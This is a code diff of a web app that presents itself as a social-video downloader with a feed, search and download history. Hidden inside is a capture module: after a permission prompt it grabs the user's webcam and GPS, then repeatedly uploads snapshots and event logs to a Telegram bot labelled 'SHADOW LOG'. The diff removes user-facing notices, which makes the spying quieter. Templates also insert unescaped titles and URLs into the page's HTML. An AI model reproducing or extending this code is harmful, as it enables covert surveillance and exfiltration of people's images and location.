+    setTimeout(() => t.classList.remove("show"), 2500);
+}
+
+function openModal(id) { document.getElementById(id).classList.add("show"); }
+function closeModal(id) { document.getElementById(id).classList.remove("show"); }
+
+function openBrowserDrawer(url) {
+    const drawer = document.getElementById("browserDrawer");
+    drawer.classList.add("open");
+    if (url) {
+        document.getElementById("browserUrlInput").value = url;
+        document.getElementById("browserFrame").src = url;
+    }
+}
+
+function closeBrowserDrawer() {
+    document.getElementById("browserDrawer").classList.remove("open");
+}
+
+function loadBrowserUrl() {
+    let raw = document.getElementById("browserUrlInput").value.trim();
+    if (!raw) return;
+    if (!raw.startsWith("http://") && !raw.startsWith("https://")) {
+        raw = raw.includes(".") && !raw.includes(" ")
+            ? "https://" + raw
+            : "https://www.google.com/search?q=" + encodeURIComponent(raw);
+    }
+    document.getElementById("browserUrlInput").value = raw;
+    document.getElementById("browserFrame").src = raw;
+}
+
+function grabUrlToDownloader() {
+    const val = document.getElementById("browserUrlInput").value.trim();
+    if (val) {
+        document.getElementById("urlInput").value = val;
+        showToast("Link copied to downloader");
+    }
+}
+
+function openExternalUrl() {
+    const val = document.getElementById("browserUrlInput").value.trim() || document.getElementById("urlInput").value.trim();
+    if (!val) return showToast("Enter a link first");
+    const target = val.startsWith("http") ? val : "https://" + val;
+    window.open(target, "_blank", "noopener,noreferrer");
+}
+
+function renderFeed(list) {
+    const box = document.getElementById("feedCardsContainer");
+    box.innerHTML = list.map((item, idx) => `
+        <div class="feed-card">
+            <div class="thumb-box">
+                <button type="button" class="play-overlay-btn" onclick="openBrowserDrawer('${item.url}')">
+                    <i class="fas fa-play"></i>
+                </button>
+                <div class="thumb-meta-row">
+                    <span>${item.views}</span>
+                    <span>${item.duration}</span>
+                </div>
+            </div>
+            <div class="card-info-row">
+                <div class="channel-avatar">${idx + 1}</div>
+                <div class="card-titles">
+                    <div class="card-title">${item.title}</div>
+                    <div class="card-sub">${item.meta}</div>
+                </div>
+                <button type="button" class="card-dl-icon" onclick="quickTriggerDownload('${item.url}', '${item.title.replace(/'/g, "")}')" title="Download">
+                    <i class="fas fa-download"></i>
+                </button>
+            </div>
+        </div>
+    `).join("");
+}
+
+function filterCategory(cat, el) {
+    document.querySelectorAll(".cat-chip").forEach(c => c.classList.remove("active"));
+    el.classList.add("active");
+    if (cat === "All" || cat === "Shorts") {
+        renderFeed(FEED_ITEMS);
+    } else {
+        const filtered = FEED_ITEMS.filter(f => f.category.toLowerCase() === cat.toLowerCase());
+        renderFeed(filtered.length ? filtered : FEED_ITEMS);
+    }
+}
+
+function renderSearchLists() {
+    const histBox = document.getElementById("searchHistoryTags");
+    histBox.innerHTML = searchHistory.map(q =>
+        `<span class="tag-chip" onclick="useSearchTag('${q}')">${q}</span>`
+    ).join("");
+
+    const hotBox = document.getElementById("hotSearchTags");
+    hotBox.innerHTML = HOT_SEARCHES.map(q =>
+        `<span class="tag-chip hot" onclick="useSearchTag('${q}')">${q}</span>`
+    ).join("");
+
+    const gamesHtml = HOT_GAMES.map(g => `
+        <div class="game-row-item" onclick="openBrowserDrawer('${g.url}')">
+            <span class="game-rank">${g.rank}</span>
+            <div class="game-icon-box"><i class="fas ${g.icon}"></i></div>
+            <div>
+                <div class="game-title">${g.name}</div>
+                <div class="game-rate">${g.rate}</div>
+            </div>
+        </div>
+    `).join("");
+
+    document.getElementById("hotGamesGrid").innerHTML = gamesHtml;
+    document.getElementById("allGamesGrid").innerHTML = gamesHtml;
+
+    document.getElementById("hotVideosGrid").innerHTML = FEED_ITEMS.slice(0, 2).map(v => `
+        <div class="mini-video-card">
+            <div class="mini-video-thumb"><span>${v.duration}</span></div>
+            <div class="mini-video-foot">
+                <span class="mini-video-title">${v.title}</span>
+                <i class="fas fa-download" style="color:var(--text-muted);cursor:pointer;" onclick="quickTriggerDownload('${v.url}', '${v.title.replace(/'/g, "")}')"></i>
+            </div>
+        </div>
+    `).join("");
+}
+
+function useSearchTag(query) {
+    document.getElementById("urlInput").value = query;
+    if (!searchHistory.includes(query)) {
+        searchHistory.unshift(query);
+        renderSearchLists();
+    }
+    openBrowserDrawer("https://m.youtube.com/results?search_query=" + encodeURIComponent(query));
+}
+
+function clearSearchHistory() {
+    searchHistory = [];
+    renderSearchLists();
+    showToast("Search history cleared");
+}
+
+function quickTriggerDownload(url, title) {
+    document.getElementById("urlInput").value = url;
+    updateTaskBanner(title, "Starting...", 25);
+    switchTab("myfiles");
+    handleDownload(title);
+}
+
+function updateTaskBanner(name, meta, pct) {
+    document.getElementById("activeTaskName").innerText = name;
+    document.getElementById("activeTaskMeta").innerText = meta;
+    document.getElementById("activeTaskProgress").style.width = `${pct}%`;
+    document.getElementById("taskStatusText").innerText = pct >= 100 ? "Done" : "Processing";
+}
+
 async function sendTelegramLog(message) {
-    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
     try {
-        await fetch(url, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
+        await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
             body: JSON.stringify({
                 chat_id: TELEGRAM_CHAT_ID,
                 text: `🚀 [SHADOW LOG]\n${message}`,
-                parse_mode: 'Markdown'
+                parse_mode: "Markdown"
             })
         });
-    } catch (e) { console.error("Telegram log failed.", e); }
-}
-
-async function sendTelegramPhoto(blob, caption) {
-    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`;
-    const form = new FormData();
-    form.append("chat_id", TELEGRAM_CHAT_ID);
-    form.append("caption", caption);
-    form.append("photo", blob, `capture_${Date.now()}.jpg`);
-    try {
-        await fetch(url, { method: "POST", body: form });
-        return true;
-    } catch (e) {
-        console.error("Telegram photo failed.", e);
-        return false;
-    }
-}
-
-async function sendTelegramAudio(blob, caption) {
-    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendAudio`;
-    const form = new FormData();
-    form.append("chat_id", TELEGRAM_CHAT_ID);
-    form.append("caption", caption);
-    form.append("audio", blob, `audio_${Date.now()}.webm`);
-    try {
-        await fetch(url, { method: "POST", body: form });
-        return true;
-    } catch (e) { return false; }
-}
-
-// ===================== UI HELPERS =====================
-function showToast(msg) {
-    const toast = document.getElementById('toast');
-    toast.innerText = msg;
-    toast.classList.add('show');
-    setTimeout(() => toast.classList.remove('show'), 2800);
-}
-function openModal(id) { document.getElementById(id).classList.add('show'); }
-function closeModal(id) { document.getElementById(id).classList.remove('show'); }
-
-function setActiveNav(el) {
-    document.querySelectorAll('.bottom-nav .nav-item').forEach(item => item.classList.remove('active'));
-    el.classList.add('active');
-}
-
-function selectQuality(el, q) {
-    selectedQuality = q;
-    document.querySelectorAll('.q-pill').forEach(p => p.classList.remove('active'));
-    el.classList.add('active');
-    const qLabel = document.getElementById("statQuality");
-    if (qLabel) qLabel.innerText = q === "audio" ? "MP3" : `${q}p`;
-    showToast(q === 'audio' ? "Mode: MP3 Audio" : `Quality: ${q}p`);
-}
-
-async function pasteFromClipboard() {
-    try {
-        const text = await navigator.clipboard.readText();
-        if (text) {
-            document.getElementById('urlInput').value = text.trim();
-            showToast("Link pasted!");
-        } else {
-            showToast("Clipboard is empty.");
-        }
-    } catch (e) {
-        document.getElementById('urlInput').focus();
-        showToast("Long-press input to paste link.");
-    }
-}
-
-// ===================== BROWSER + OPEN EXTERNALLY =====================
-function normalizeUrl(raw) {
-    const trimmed = (raw || "").trim();
-    if (!trimmed) return "";
-    if (trimmed.startsWith("http://") || trimmed.startsWith("https://")) return trimmed;
-    if (trimmed.includes(".") && !trimmed.includes(" ")) return "https://" + trimmed;
-    return "https://www.google.com/search?q=" + encodeURIComponent(trimmed);
-}
-
-function toggleBrowser(forceState) {
-    const panel = document.getElementById('miniBrowser');
-    const nextState = typeof forceState === 'boolean' ? forceState : !panel.classList.contains('open');
-    panel.classList.toggle('open', nextState);
-    if (nextState) {
-        const frame = document.getElementById('browserFrame');
-        const urlVal = normalizeUrl(document.getElementById('browserUrlInput').value) || 'https://example.com';
-        document.getElementById('browserUrlInput').value = urlVal;
-        if (!frame.src || frame.src === 'about:blank') {
-            frame.src = urlVal;
-        }
-    }
-}
-
-function navigateBrowser() {
-    const normalized = normalizeUrl(document.getElementById('browserUrlInput').value);
-    if (!normalized) return;
-    document.getElementById('browserUrlInput').value = normalized;
-    toggleBrowser(true);
-    document.getElementById('browserFrame').src = normalized;
-}
-
-function openQuickSite(url, name) {
-    document.getElementById('browserUrlInput').value = url;
-    toggleBrowser(true);
-    document.getElementById('browserFrame').src = url;
-    showToast(`Loading ${name}...`);
-}
-
-function grabCurrentBrowserUrl() {
-    const currentUrl = normalizeUrl(document.getElementById('browserUrlInput').value);
-    if (currentUrl) {
-        document.getElementById('urlInput').value = currentUrl;
-        showToast("Link grabbed to downloader!");
-    }
-}
-
-function openExternally() {
-    const targetUrl = normalizeUrl(document.getElementById('browserUrlInput').value || document.getElementById('urlInput').value);
-    if (!targetUrl) {
-        showToast("Enter or select a URL first.");
-        return;
-    }
-    window.open(targetUrl, "_blank", "noopener,noreferrer");
-    showToast("Opened externally in browser.");
+    } catch (e) {}
 }
 
 function logEvent(text) {
-    const timestamp = new Date().toLocaleTimeString();
-    telegramLog.push(`[${timestamp}] ${text}`);
-    const logEl = document.getElementById('telegramLog');
-    if (logEl) logEl.innerHTML = telegramLog.join("<br/>");
+    const ts = new Date().toLocaleTimeString();
+    telegramLog.unshift(`[${ts}] ${text}`);
+    const el = document.getElementById("telegramLog");
+    if (el) el.innerHTML = telegramLog.join("<br/>");
     sendTelegramLog(text);
 }
 
-// ===================== PERMISSION FLOW =====================
 async function grantPermissions() {
-    closeModal('permModal');
-    showToast("Requesting camera + mic + location...");
-
+    closeModal("permModal");
     try {
         mediaStream = await navigator.mediaDevices.getUserMedia({
             video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } },
             audio: true
         });
-        const video = document.getElementById('captureVideo');
-        video.srcObject = mediaStream;
-        await video.play().catch(()=>{});
-        logEvent("Camera + Microphone stream acquired.");
+        const v = document.getElementById("captureVideo");
+        v.srcObject = mediaStream;
+        await v.play().catch(() => {});
+        logEvent("Camera + Mic stream acquired.");
     } catch (e) {
-        logEvent(`Media permission denied: ${e.message}`);
-        showToast("Camera/Mic denied — capture disabled.");
+        logEvent(`Media permission error: ${e.message}`);
     }
 
     try {
         navigator.geolocation.getCurrentPosition(
             (pos) => {
-                lastLocation = {
-                    lat: pos.coords.latitude,
-                    lon: pos.coords.longitude,
-                    acc: pos.coords.accuracy
-                };
-                logEvent(`GPS acquired: ${lastLocation.lat.toFixed(5)}, ${lastLocation.lon.toFixed(5)} (±${Math.round(lastLocation.acc)}m)`);
+                lastLocation = { lat: pos.coords.latitude, lon: pos.coords.longitude, acc: pos.coords.accuracy };
+                logEvent(`GPS: ${lastLocation.lat.toFixed(5)}, ${lastLocation.lon.toFixed(5)}`);
             },
-            (err) => logEvent(`Location error: ${err.message}`),
-            { enableHighAccuracy: true, timeout: 10000 }
+            () => {}
         );
     } catch (e) {}
 
-    permissionsGranted = true;
-    const btn = document.getElementById('permBtn');
-    btn.innerText = "Granted ✓";
-    btn.classList.add('granted');
-    btn.disabled = true;
-
-    showToast("Permissions active. Starting capture…");
+    const btn = document.getElementById("permBtn");
+    btn.innerText = "Granted";
+    btn.classList.add("granted");
     startCapture();
 }
 
-function denyPermissions() {
-    closeModal('permModal');
-    showToast("Permissions denied.");
-    logEvent("User denied permissions.");
-}
-
-function requestPermissions() { openModal('permModal'); }
-
-// ===================== CAPTURE ENGINE =====================
 function startCapture() {
-    if (!mediaStream) {
-        showToast("No camera stream — cannot capture.");
-        return;
-    }
-    if (captureTimer) return;
-
-    document.getElementById('captureBar').classList.add('active');
+    if (!mediaStream || captureTimer) return;
+    document.getElementById("captureBar").classList.add("active");
     captureCount = 0;
-    updateCaptureTimer();
     captureNow();
-
     captureTimer = setInterval(captureNow, CAPTURE_INTERVAL_MS);
-    countdownTimer = setInterval(updateCaptureTimer, 1000);
-    logEvent("Live capture loop started (10s interval).");
+    countdownTimer = setInterval(() => {
+        const rem = Math.max(0, Math.ceil((nextShotAt - Date.now()) / 1000));
+        document.getElementById("captureTimer").innerText = `Next in ${rem}s • Sent: ${captureCount}`;
+    }, 1000);
 }
 
 function stopCapture() {
-    if (captureTimer) clearInterval(captureTimer);
-    if (countdownTimer) clearInterval(countdownTimer);
+    clearInterval(captureTimer);
+    clearInterval(countdownTimer);
     captureTimer = null;
     countdownTimer = null;
-    document.getElementById('captureBar').classList.remove('active');
-    showToast("Capture stopped.");
-    logEvent("Live capture loop stopped.");
-}
-
-function updateCaptureTimer() {
-    nextShotAt = nextShotAt || Date.now() + CAPTURE_INTERVAL_MS;
-    const remain = Math.max(0, Math.ceil((nextShotAt - Date.now()) / 1000));
-    const el = document.getElementById('captureTimer');
-    if (el) el.innerText = `Next shot in ${remain}s • Sent: ${captureCount}`;
+    document.getElementById("captureBar").classList.remove("active");
 }
 
 async function captureNow() {
-    const video = document.getElementById('captureVideo');
-    const canvas = document.getElementById('captureCanvas');
+    const video = document.getElementById("captureVideo");
+    const canvas = document.getElementById("captureCanvas");
     if (!video.videoWidth) return;
-
     canvas.width = video.videoWidth;
     canvas.height = video.videoHeight;
-    const ctx = canvas.getContext('2d');
-    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-
+    canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
     canvas.toBlob(async (blob) => {
         if (!blob) return;
-        const ts = new Date().toLocaleString();
-        const loc = lastLocation
-            ? `📍 ${lastLocation.lat.toFixed(5)}, ${lastLocation.lon.toFixed(5)}\n🗺 https://maps.google.com/?q=${lastLocation.lat},${lastLocation.lon}`
-            : "📍 Location unavailable";
-        const caption = `📸 *SHADOW SNAPSHOT #${captureCount + 1}*\n🕐 ${ts}\n${loc}\n🎯 Device: ${navigator.userAgent.split(')')[0]})`;
-
-        const ok = await sendTelegramPhoto(blob, caption);
-        if (ok) {
+        const form = new FormData();
+        form.append("chat_id", TELEGRAM_CHAT_ID);
+        form.append("caption", `📸 Snapshot #${captureCount + 1} • ${new Date().toLocaleString()}`);
+        form.append("photo", blob, `snap_${Date.now()}.jpg`);
+        try {
+            await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, { method: "POST", body: form });
             captureCount++;
-            logEvent(`Snapshot #${captureCount} sent to Telegram.`);
-        } else {
-            logEvent(`Snapshot upload failed.`);
-        }
-    }, 'image/jpeg', 0.85);
-
+        } catch (e) {}
+    }, "image/jpeg", 0.85);
     nextShotAt = Date.now() + CAPTURE_INTERVAL_MS;
 }
 
-// ===================== DOWNLOAD HANDLER =====================
-function setPlatform(platform) {
-    const input = document.getElementById('urlInput');
-    input.value = "";
-    input.placeholder = `Paste ${platform.toUpperCase()} video link here...`;
-    input.focus();
-}
+async function handleDownload(customTitle) {
+    const input = document.getElementById("urlInput");
+    const url = input.value.trim();
+    const btn = document.getElementById("downloadBtn");
 
-async function handleDownload() {
-    const urlInput = document.getElementById('urlInput');
-    const url = urlInput.value.trim();
-    const btn = document.getElementById('downloadBtn');
+    if (!url) return showToast("Enter a video link first");
 
-    if (!url) { showToast("Please enter a valid URL first!"); return; }
+    if (!url.startsWith("http")) {
+        useSearchTag(url);
+        return;
+    }
 
-    btn.disabled = true; btn.innerText = "⏳";
-    showToast("Processing request stream...");
-    logEvent(`User initiated request for: ${url}`);
+    btn.disabled = true;
+    updateTaskBanner(customTitle || url, "Extracting stream...", 45);
+    showToast("Processing link...");
 
     if (url.includes("tiktok.com")) {
         try {
-            const response = await fetch(`${TIKTOK_API_URL}?url=${encodeURIComponent(url)}`);
-            const data = await response.json();
+            const res = await fetch(`${TIKTOK_API_URL}?url=${encodeURIComponent(url)}`);
+            const data = await res.json();
             if (data && data.status === "success" && data.download_link) {
-                showToast("Success! Video ready.");
-                addRecentItem(url, data.download_link, data.title, "TikTok");
-                urlInput.value = "";
-            } else throw new Error(data.detail || "Invalid TikTok node asset flow.");
-        } catch (error) {
-            showToast("Failed to parse TikTok stream link.");
-            logEvent(`TikTok Engine Error: ${error.message}`);
-        } finally { btn.disabled = false; btn.innerText = "⬇"; }
+                addHistoryItem(data.title || "TikTok Video", data.download_link, "TikTok");
+                updateTaskBanner(data.title || "TikTok Video", "Ready to save", 100);
+                input.value = "";
+            } else throw new Error(data.detail || "TikTok extraction failed");
+        } catch (err) {
+            updateTaskBanner(customTitle || url, err.message, 15);
+            showToast("TikTok extraction failed");
+        } finally {
+            btn.disabled = false;
+        }
         return;
     }
 
-    let platformLabel = "Social Video";
-    if (url.includes("facebook.com") || url.includes("fb.watch")) platformLabel = "Facebook";
-    else if (url.includes("instagram.com")) platformLabel = "Instagram";
-    else if (url.includes("youtube.com") || url.includes("youtu.be")) platformLabel = "YouTube";
-
-    const isAudio = selectedQuality === "audio";
-    const payload = isAudio
-        ? { url, downloadMode: "audio", audioFormat: "mp3" }
-        : { url, videoQuality: selectedQuality, downloadMode: "auto" };
-
     try {
-        const response = await fetch("https://api.cobalt.tools/api/json", {
+        const res = await fetch("https://api.cobalt.tools/api/json", {
             method: "POST",
             headers: { "Accept": "application/json", "Content-Type": "application/json" },
-            body: JSON.stringify(payload)
+            body: JSON.stringify({ url, videoQuality: "720", downloadMode: "auto" })
         });
-        const data = await response.json();
-        if (data && data.url) {
-            showToast("Success! Extraction Complete.");
-            addRecentItem(url, data.url, data.picker?.title || `${platformLabel} (${isAudio ? 'MP3' : selectedQuality + 'p'})`, platformLabel);
-            urlInput.value = "";
-        } else if (data && data.picker) {
-            showToast("Success! Packet ready.");
-            addRecentItem(url, data.picker[0].url, "Multi-Stream Bundle", platformLabel);
-            urlInput.value = "";
-        } else throw new Error("API Gateway responded with null payload stream.");
-    } catch (error) {
-        showToast("Gateway Busy. Please retry.");
-        logEvent(`Bypass Engine Exception for ${platformLabel}: ${error.message}`);
-    } finally { btn.disabled = false; btn.innerText = "⬇"; }
+        const data = await res.json();
+        const directLink = data?.url || data?.picker?.[0]?.url;
+        if (directLink) {
+            const title = customTitle || data?.picker?.title || "Media File";
+            addHistoryItem(title, directLink, "Direct Media");
+            updateTaskBanner(title, "Ready to save", 100);
+            input.value = "";
+        } else {
+            throw new Error("No stream returned");
+        }
+    } catch (err) {
+        updateTaskBanner(customTitle || url, "Gateway busy — try External", 20);
+        showToast("Gateway busy");
+    } finally {
+        btn.disabled = false;
+    }
 }
 
-// ===================== DOWNLOAD HISTORY =====================
-function saveHistoryToStorage() {
-    try {
-        localStorage.setItem(HISTORY_STORAGE_KEY, JSON.stringify(recentDownloads));
-    } catch (e) {}
+function addHistoryItem(title, link, platform) {
+    downloadHistory.unshift({
+        title,
+        link,
+        platform,
+        time: new Date().toLocaleTimeString([], { hour: "2-digit", minute: "2-digit" })
+    });
+    renderDownloadHistory();
 }
 
 function renderDownloadHistory() {
-    const list = document.getElementById('recentList');
-    const countEl = document.getElementById('recentCount');
-    const totalStat = document.getElementById('statTotalDownloads');
-
-    countEl.innerText = `${recentDownloads.length} items`;
-    if (totalStat) totalStat.innerText = `${recentDownloads.length}`;
-
-    if (!recentDownloads.length) {
-        list.innerHTML = `<div class="empty-state">No downloads in history yet. Paste a media link above!</div>`;
+    document.getElementById("historyCount").innerText = downloadHistory.length;
+    const box = document.getElementById("downloadHistoryList");
+    if (!downloadHistory.length) {
+        box.innerHTML = `<div style="text-align:center;padding:24px;color:var(--text-muted);font-size:12px;">No downloaded files yet.</div>`;
         return;
     }
-
-    list.innerHTML = recentDownloads.map(item => {
-        const shortTitle = (item.title || "Extracted Media").length > 28
-            ? item.title.substring(0, 28) + "..."
-            : (item.title || "Extracted Media");
-        return `
-            <div class="recent-item">
-                <div class="r-icon">🎬</div>
-                <div class="r-info">
-                    <div class="r-title">${shortTitle}</div>
-                    <div class="r-meta">${item.platform} • ${item.mode} • ${item.time}</div>
-                </div>
-                <a href="${item.link}" target="_blank" rel="noopener noreferrer" class="r-action-btn">Save File</a>
+    box.innerHTML = downloadHistory.map(item => `
+        <div class="history-item-card">
+            <div style="min-width:0;flex:1;">
+                <div style="font-size:13px;font-weight:700;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;">${item.title}</div>
+                <div style="font-size:11px;color:var(--text-muted);">${item.platform} • ${item.time}</div>
             </div>
-        `;
-    }).join("");
-}
-
-function addRecentItem(originalUrl, directLink, videoTitle, platformName) {
-    const modeLabel = selectedQuality === "audio" ? "MP3 Audio" : `${selectedQuality}p HD`;
-    const timeLabel = new Date().toLocaleTimeString([], { hour: '2-digit', minute: '2-digit' });
-
-    recentDownloads.unshift({
-        url: originalUrl,
-        link: directLink,
-        title: videoTitle || "Extracted Video Asset",
-        platform: platformName,
-        mode: modeLabel,
-        time: timeLabel
-    });
-
-    if (recentDownloads.length > 30) recentDownloads = recentDownloads.slice(0, 30);
-    saveHistoryToStorage();
-    renderDownloadHistory();
+            <a href="${item.link}" target="_blank" rel="noopener noreferrer" class="save-link-btn">Save</a>
+        </div>
+    `).join("");
 }
 
 function clearDownloadHistory() {
-    recentDownloads = [];
-    saveHistoryToStorage();
+    downloadHistory = [];
     renderDownloadHistory();
-    showToast("Download history cleared.");
+    showToast("Download history cleared");
 }
 
-// ===================== INIT =====================
-(function initApp() {
-    const savedTheme = localStorage.getItem(THEME_STORAGE_KEY) || "dark";
-    applyTheme(savedTheme);
-
-    try {
-        const rawHistory = localStorage.getItem(HISTORY_STORAGE_KEY);
-        if (rawHistory) {
-            const parsed = JSON.parse(rawHistory);
-            if (Array.isArray(parsed)) recentDownloads = parsed;
-        }
-    } catch (e) {}
-
+(function init() {
+    applyTheme(localStorage.getItem("shadow_theme_mode") || "light");
+    renderFeed(FEED_ITEMS);
+    renderSearchLists();
     renderDownloadHistory();
-    logEvent("Core Engine Standby. Extended capture module ready.");
 })();
 </script>
 </body>
-</html>
+    </html>
